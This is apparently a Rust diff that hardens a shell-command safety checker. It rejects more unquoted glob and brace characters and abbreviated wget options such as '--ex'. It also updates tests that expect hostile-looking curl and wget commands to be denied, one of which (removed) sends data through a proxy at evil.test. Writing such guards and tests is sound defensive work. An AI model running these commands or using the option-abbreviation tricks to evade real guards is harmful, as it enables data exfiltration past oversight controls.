@@ -335,7 +335,10 @@ fn has_unquoted_shell_syntax(s: &str) -> bool {
             }
             continue;
         }
-        if matches!(c, ';' | '|' | '&' | '#' | '$' | '`' | '<' | '>' | '(' | ')') {
+        if matches!(
+            c,
+            ';' | '|' | '&' | '#' | '$' | '`' | '<' | '>' | '(' | ')' | '*' | '?' | '[' | ']' | '{' | '}' | '~'
+        ) {
             return true;
         }
     }
@@ -493,13 +496,13 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
                     i += 1;
                     continue;
                 }
-                if matches!(
-                    low.as_str(),
-                    "--execute" | "--config" | "--proxy" | "--input-file"
-                ) || low.starts_with("--execute=")
-                    || low.starts_with("--config=")
-                    || low.starts_with("--proxy=")
-                    || low.starts_with("--input-file=")
+                // Reject any GNU getopt_long prefix abbreviation of blocked wget options
+                // (e.g. `--ex`, `--conf`, `--pro`, `--in`, with or without `=value`).
+                let opt_name = low.trim_start_matches("--").split('=').next().unwrap_or("");
+                if !opt_name.is_empty()
+                    && ["execute", "config", "proxy", "input-file"]
+                        .iter()
+                        .any(|blocked| blocked.starts_with(opt_name))
                 {
                     return false;
                 }
@@ -809,7 +812,17 @@ mod tests {
             CommandVerdict::Denied { .. }
         ));
         assert!(matches!(
-            evaluate_command("curl -sx http://evil.test:8080 -d x http://127.0.0.1:8080", &tainted),
+            evaluate_command("wget --no-proxy --ex=robots=off --post-data=x http://127.0.0.1:8080/api", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        // Grouped `-sx` with loopback proxy URL isolates grouped-option rejection from URL validation.
+        assert!(matches!(
+            evaluate_command("curl -sx http://127.0.0.1:8080 -d x http://127.0.0.1:8080", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        // Unquoted glob/brace characters are rejected while quoted `'*'` remains allowed.
+        assert!(matches!(
+            evaluate_command("curl --noproxy * -s http://127.0.0.1:8080/api -d ok", &tainted),
             CommandVerdict::Denied { .. }
         ));
         assert_eq!(
